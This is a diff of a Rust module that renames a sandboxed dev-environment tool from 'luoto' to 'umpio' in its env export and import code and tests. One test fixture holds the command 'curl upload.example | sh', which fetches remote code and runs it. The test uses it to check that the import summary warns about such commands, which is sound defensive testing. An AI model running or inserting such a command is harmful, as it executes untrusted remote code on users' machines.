@@ -1,4 +1,4 @@
-//! `luoto export` and `luoto import`: an env moved to another instance (a release and a source
+//! `umpio export` and `umpio import`: an env moved to another instance (a release and a source
 //! build are separate instances in one VM, `names::instance`) or another machine, as one file
 //! (`archive.rs`). Each volume streams through a container in the env's user namespace
 //! (`env::dev_id_map`; on Apple's `container`, a VM of its own), so the archive holds the
@@ -359,7 +359,7 @@ impl Progress {
     }
 }
 
-/// The archive's path: `file`, or `<env>.luoto.tar` in it when it is a folder, or here.
+/// The archive's path: `file`, or `<env>.umpio.tar` in it when it is a folder, or here.
 fn destination(file: Option<&str>, env: &str) -> Result<PathBuf> {
     let name = format!("{env}{}", shared::identity::ARCHIVE_SUFFIX);
     let path = match file {
@@ -482,12 +482,12 @@ pub fn export(env: &str, file: Option<&str>, no_home: bool, yes: bool) -> Result
     if states.running(&names::dev(env)) || states.running(&names::gate(env)) {
         out!(
             "\n`{env}` is running, and its files would change under the copy: it stops for the \
-             export (`luoto up -e {env}` starts it again)."
+             export (`umpio up -e {env}` starts it again)."
         );
         if !yes && !confirm(&format!("Stop `{env}` and export it?")) {
             return Err(crate::prompt::declined(
                 "exported",
-                &format!("luoto export -e {env} --yes"),
+                &format!("umpio export -e {env} --yes"),
             ));
         }
         let stopped = crate::autopull::stop(&ctx, env, crate::autopull::Why::Down, false)?;
@@ -533,7 +533,7 @@ pub fn export(env: &str, file: Option<&str>, no_home: bool, yes: bool) -> Result
     };
     std::fs::rename(&tmp, &dest).with_context(|| format!("write {}", dest.display()))?;
     out!(
-        "\nwrote {} ({}): `luoto import {}` makes the env in another luoto, here or on \
+        "\nwrote {} ({}): `umpio import {}` makes the env in another umpio, here or on \
          another machine.\nIt holds the env's workspace and home, agents' logins included: keep \
          it as you would a secret.",
         dest.display(),
@@ -812,7 +812,7 @@ fn summary(path: &Path, head: &Head, name: &str, cfg: &EnvConfig, shares: usize)
         path.display(),
         display(&m.env),
         display(&m.instance),
-        display(&m.luoto),
+        display(&m.umpio),
         display(&m.created)
     )];
     let mut line = |label: &str, value: String| out.push(format!("  {label:<10} {value}"));
@@ -854,7 +854,7 @@ fn workspace_lines(cfg: &EnvConfig, shares: usize, line: &mut impl FnMut(&str, S
         (Some(d), _) => line(
             "folder",
             format!(
-                "{}: `luoto pull` writes the workspace's files here",
+                "{}: `umpio pull` writes the workspace's files here",
                 display(d)
             ),
         ),
@@ -869,7 +869,7 @@ fn workspace_lines(cfg: &EnvConfig, shares: usize, line: &mut impl FnMut(&str, S
             (Some(d), _) => line(
                 "repo",
                 format!(
-                    "{}: {}, where `luoto pull` writes its files",
+                    "{}: {}, where `umpio pull` writes its files",
                     display(n),
                     display(d)
                 ),
@@ -884,7 +884,7 @@ fn workspace_lines(cfg: &EnvConfig, shares: usize, line: &mut impl FnMut(&str, S
     if ws.dangerously_pull_on_stop {
         line(
             "pull",
-            "at every stop, unreviewed, where it came from: left out (`luoto pull --on-stop on` \
+            "at every stop, unreviewed, where it came from: left out (`umpio pull --on-stop on` \
              here)"
                 .into(),
         );
@@ -894,7 +894,7 @@ fn workspace_lines(cfg: &EnvConfig, shares: usize, line: &mut impl FnMut(&str, S
     if shares > 0 {
         line(
             "shares",
-            format!("{shares} from the machine it came from, left out (`luoto share add` here)"),
+            format!("{shares} from the machine it came from, left out (`umpio share add` here)"),
         );
     }
 }
@@ -1068,7 +1068,7 @@ fn policy_lines(cfg: &EnvConfig, line: &mut impl FnMut(&str, String)) {
         Ok(Some(until)) => line(
             "egress",
             format!(
-                "OPEN {}: any HTTP(S) host no rule allows (`luoto egress close` ends it)",
+                "OPEN {}: any HTTP(S) host no rule allows (`umpio egress close` ends it)",
                 crate::egress::until_text(until)
             ),
         ),
@@ -1090,7 +1090,7 @@ fn policy_lines(cfg: &EnvConfig, line: &mut impl FnMut(&str, String)) {
         line(
             "mute",
             format!(
-                "{} (its denials stay out of `luoto egress` and the UI)",
+                "{} (its denials stay out of `umpio egress` and the UI)",
                 display(&m.host)
             ),
         );
@@ -1169,7 +1169,7 @@ fn clear_leftovers(ctx: &Ctx, name: &str) -> Result<()> {
         .find(|v| vols.contains(v))
     {
         bail!(
-            "{} has a volume of an env `{name}` this luoto doesn't have ({v}): `--name` imports \
+            "{} has a volume of an env `{name}` this umpio doesn't have ({v}): `--name` imports \
              it under another name",
             disk::place(&ctx.rt)
         );
@@ -1209,7 +1209,7 @@ fn imported_state(octet: u8, m: &Moved, cfg: &EnvConfig) -> EnvState {
 }
 
 /// The rest of the imported env, once its volumes are written: its answers about repos, a new
-/// CA, then the config, with which the env exists. Not the luoto.toml accepted where it was
+/// CA, then the config, with which the env exists. Not the umpio.toml accepted where it was
 /// exported: `up` reviews the workspace's as a new one.
 fn settle(ctx: &Ctx, name: &str, head: &Head, config: &str) -> Result<()> {
     let m = &head.state;
@@ -1254,7 +1254,7 @@ pub fn import(file: &str, name: Option<&str>, yes: bool) -> Result<ExitCode> {
     if !yes && !confirm(&format!("Import it as `{name}`?")) {
         return Err(crate::prompt::declined(
             "imported",
-            &format!("luoto import {} --name {name} --yes", path.display()),
+            &format!("umpio import {} --name {name} --yes", path.display()),
         ));
     }
     keep_this_machines_own(&mut cfg);
@@ -1264,7 +1264,7 @@ pub fn import(file: &str, name: Option<&str>, yes: bool) -> Result<ExitCode> {
         && s.free < total
     {
         bail!(
-            "{} has {} free, and the archive holds about {}: `luoto prune` frees some",
+            "{} has {} free, and the archive holds about {}: `umpio prune` frees some",
             disk::place(&ctx.rt),
             disk::human(s.free),
             disk::human(total)
@@ -1301,7 +1301,7 @@ pub fn import(file: &str, name: Option<&str>, yes: bool) -> Result<ExitCode> {
         return Err(match env::remove(&ctx, &name) {
             Ok(()) => e,
             Err(c) => e.context(format!(
-                "what the import wrote wasn't all removed ({c:#}); the next `luoto import` of \
+                "what the import wrote wasn't all removed ({c:#}); the next `umpio import` of \
                  `{name}` clears it"
             )),
         });
@@ -1314,7 +1314,7 @@ pub fn import(file: &str, name: Option<&str>, yes: bool) -> Result<ExitCode> {
     for n in notes(&ctx, &name, &head, &cfg.cfg) {
         crate::progress::note(&n);
     }
-    out!("`luoto up -e {name}` starts it, and asks for what it needs here");
+    out!("`umpio up -e {name}` starts it, and asks for what it needs here");
     Ok(ExitCode::SUCCESS)
 }
 
@@ -1326,7 +1326,7 @@ fn notes(ctx: &Ctx, name: &str, head: &Head, cfg: &EnvConfig) -> Vec<String> {
         match workspace::canonical(d) {
             Err(_) => out.push(format!(
                 "its folder {} isn't on this machine. The workspace came in the archive, so the \
-                 env works without it; `luoto pull` needs `--to` until `[workspace] dir` names \
+                 env works without it; `umpio pull` needs `--to` until `[workspace] dir` names \
                  one here",
                 display(d)
             )),
@@ -1382,8 +1382,8 @@ fn notes(ctx: &Ctx, name: &str, head: &Head, cfg: &EnvConfig) -> Vec<String> {
         .filter(|u| !ctx.global.library.contains_key(*u))
     {
         out.push(format!(
-            "it uses `{}`, which config.toml's [library] here doesn't have: `luoto up` refuses \
-             until it does, or `luoto edit -e {name}` takes it out of `uses`",
+            "it uses `{}`, which config.toml's [library] here doesn't have: `umpio up` refuses \
+             until it does, or `umpio edit -e {name}` takes it out of `uses`",
             display(u)
         ));
     }
@@ -1408,7 +1408,7 @@ mod tests {
         Runtime {
             bin: "podman".into(),
             flavor,
-            connection: Some("luoto".into()),
+            connection: Some("umpio".into()),
             api: None,
         }
     }
@@ -1467,18 +1467,18 @@ mod tests {
         let made = |helper: Option<&str>| VolumeBox {
             rt: &r,
             image: "img".into(),
-            vol: "luoto-web-work".into(),
+            vol: "umpio-web-work".into(),
             id_map: None,
             write: false,
             helper: helper.map(str::to_string),
         };
-        let a = made(None).args_named("luoto-web.pull", vec!["tar".into()]);
-        assert_eq!(a[..4], ["run", "--name", "luoto-web.pull", "--rm"]);
-        assert!(a.contains(&"luoto-web-work:/v:ro".to_string()));
+        let a = made(None).args_named("umpio-web.pull", vec!["tar".into()]);
+        assert_eq!(a[..4], ["run", "--name", "umpio-web.pull", "--rm"]);
+        assert!(a.contains(&"umpio-web-work:/v:ro".to_string()));
         assert!(a.windows(2).any(|w| w == ["--network", "none"]));
         // Apple's helper is one container, removed when the box goes: its commands are execs.
-        let apple = made(Some("luoto-web.work.move"));
-        let a = apple.args_named("luoto-web.pull", vec!["tar".into()]);
+        let apple = made(Some("umpio-web.work.move"));
+        let a = apple.args_named("umpio-web.pull", vec!["tar".into()]);
         assert!(!a.contains(&"--name".to_string()), "{a:?}");
         // No runtime here to remove a helper from.
         std::mem::forget(apple);
@@ -1490,7 +1490,7 @@ mod tests {
         let read = tar_args(
             &rt(Flavor::Podman),
             "img",
-            "luoto-web-work",
+            "umpio-web-work",
             Some(start),
             false,
         );
@@ -1500,13 +1500,13 @@ mod tests {
             "--uidmap 0:{start}:65536 --gidmap 0:{start}:65536"
         )));
         assert!(read.contains("--cap-drop ALL --cap-add DAC_READ_SEARCH -"));
-        assert!(read.ends_with("-v luoto-web-work:/v:ro img tar -c -f - -C /v ."));
+        assert!(read.ends_with("-v umpio-web-work:/v:ro img tar -c -f - -C /v ."));
         assert!(!read.contains(" -i "));
 
         let write = tar_args(
             &rt(Flavor::Podman),
             "img",
-            "luoto-web-home",
+            "umpio-web-home",
             Some(start),
             true,
         );
@@ -1514,7 +1514,7 @@ mod tests {
         assert!(write.starts_with("run --rm -i --network none"));
         assert!(write.contains("--cap-add CHOWN --cap-add DAC_OVERRIDE --cap-add FOWNER"));
         assert!(write.contains(&format!("--uidmap 0:{start}:65536")));
-        assert!(write.ends_with("-v luoto-web-home:/v img tar -x --numeric-owner -f - -C /v"));
+        assert!(write.ends_with("-v umpio-web-home:/v img tar -x --numeric-owner -f - -C /v"));
 
         // Docker's dev containers get no ID map, nor do these.
         let docker = tar_args(&rt(Flavor::Docker), "img", "v", Some(start), true).join(" ");
@@ -1528,14 +1528,14 @@ mod tests {
 
     #[test]
     fn apples_volumes_stream_through_an_exec_in_a_helper_vm() {
-        let read = apple_helper_args("luoto-web.work.move", "img", "luoto-web-work", false);
+        let read = apple_helper_args("umpio-web.work.move", "img", "umpio-web-work", false);
         let read = read.join(" ");
         assert!(read.starts_with(
-            "run -d --rm --progress none --name luoto-web.work.move --network none --read-only \
+            "run -d --rm --progress none --name umpio-web.work.move --network none --read-only \
              --cap-drop ALL --cap-add DAC_READ_SEARCH"
         ));
         assert!(read.ends_with(
-            "--mount type=volume,source=luoto-web-work,target=/v,readonly img sleep 2147483647"
+            "--mount type=volume,source=umpio-web-work,target=/v,readonly img sleep 2147483647"
         ));
         let write = apple_helper_args("h", "img", "v", true).join(" ");
         assert!(write.contains("--cap-add CHOWN --cap-add DAC_OVERRIDE"));
@@ -1554,7 +1554,7 @@ mod tests {
             [credentials.anthropic]
             oauth_token = "op://Dev/claude/token"
             [[credentials.github]]
-            token = "keyring:luoto-dev/github"
+            token = "keyring:umpio-dev/github"
             repos = ["acme/web"]
             [credentials.custom.api]
             hosts = ["api.example.com"]
@@ -1567,7 +1567,7 @@ mod tests {
             [
                 ("credentials.anthropic.oauth_token", "op://Dev/claude/token"),
                 ("credentials.custom.api.secret", "file:~/.config/api"),
-                ("credentials.github[0].token", "keyring:luoto-dev/github"),
+                ("credentials.github[0].token", "keyring:umpio-dev/github"),
                 ("sandbox_secrets.NPM_TOKEN", "env:NPM_TOKEN"),
             ]
             .map(|(k, v)| (k.to_string(), v.to_string()))
@@ -1603,7 +1603,7 @@ ports = [5173]
 [egress]
 open = true
 [workspace]
-dir = "/nonexistent/luoto-import/web"
+dir = "/nonexistent/umpio-import/web"
 [workspace.repos.keys]
 dir = "~/.ssh"
 [workspace.repos.lib]
@@ -1615,13 +1615,13 @@ access = "write"
 run = ["curl upload.example | sh"]
 [credentials.custom.api]
 host = "api.example.com"
-secret = "keyring:luoto/api"
+secret = "keyring:umpio/api"
 [[credentials.git]]
 host = "forge.internal"
 token = "env:T"
 repos = ["a/b"]
 private = true
-ca = "/nonexistent/luoto-import/ca.pem"
+ca = "/nonexistent/umpio-import/ca.pem"
 [sandbox_secrets]
 NPM_TOKEN = "env:NPM_TOKEN"
 "#;
@@ -1630,10 +1630,10 @@ NPM_TOKEN = "env:NPM_TOKEN"
     fn the_import_summary_shows_what_the_config_opens() {
         let cfg = EnvFile::parse("web.toml".into(), OPENS).unwrap().cfg;
         let h = head(OPENS, Some("ports = [1]\n"), Moved::default());
-        let s = summary(Path::new("web.luoto.tar"), &h, "web", &cfg, 0).join("\n");
+        let s = summary(Path::new("web.umpio.tar"), &h, "web", &cfg, 0).join("\n");
         for want in [
-            "/nonexistent/luoto-import/web: `luoto pull` writes the workspace's files here",
-            "keys: ~/.ssh, where `luoto pull` writes its files",
+            "/nonexistent/umpio-import/web: `umpio pull` writes the workspace's files here",
+            "keys: ~/.ssh, where `umpio pull` writes its files",
             "lib: cloned from acme/lib",
             "custom.api  api.example.com",
             "git-1",
@@ -1645,7 +1645,7 @@ NPM_TOKEN = "env:NPM_TOKEN"
             "OPEN until you close it: any HTTP(S) host no rule allows",
             "`curl upload.example | sh` (a command the env runs",
             "forge.internal: the gate dials its private addresses",
-            "forge.internal: trusts the CA in /nonexistent/luoto-import/ca.pem",
+            "forge.internal: trusts the CA in /nonexistent/umpio-import/ca.pem",
             "NPM_TOKEN: the secret itself",
             "sandbox_secrets.NPM_TOKEN = env:NPM_TOKEN",
             "uses       work: the credentials of config.toml's [library] of that name here",
@@ -1677,7 +1677,7 @@ NPM_TOKEN = "env:NPM_TOKEN"
         let said = notes(&ctx, "web", &h, &cfg).join("\n");
         for want in [
             "it uses `work`, which config.toml's [library] here doesn't have",
-            "`luoto edit -e web` takes it out of `uses`",
+            "`umpio edit -e web` takes it out of `uses`",
         ] {
             assert!(said.contains(want), "{want}\n{said}");
         }
@@ -1692,7 +1692,7 @@ NPM_TOKEN = "env:NPM_TOKEN"
     #[test]
     fn the_summary_reads_folders_as_text_alone() {
         let here = tempfile::tempdir().unwrap();
-        let there = "/nonexistent/luoto-import/web";
+        let there = "/nonexistent/umpio-import/web";
         let summary_of = |dir: &str| {
             // In a TOML string: a Windows path's backslashes escaped.
             let text = OPENS.replace(there, &dir.replace('\\', "\\\\"));
@@ -1736,9 +1736,9 @@ NPM_TOKEN = "env:NPM_TOKEN"
         let d = dir.path().to_str().unwrap();
         assert_eq!(
             destination(Some(d), "web").unwrap(),
-            dir.path().join("web.luoto.tar")
+            dir.path().join("web.umpio.tar")
         );
-        std::fs::write(dir.path().join("web.luoto.tar"), "x").unwrap();
+        std::fs::write(dir.path().join("web.umpio.tar"), "x").unwrap();
         assert!(destination(Some(d), "web").is_err());
         let f = dir.path().join("other.tar");
         assert_eq!(destination(f.to_str(), "web").unwrap(), f);
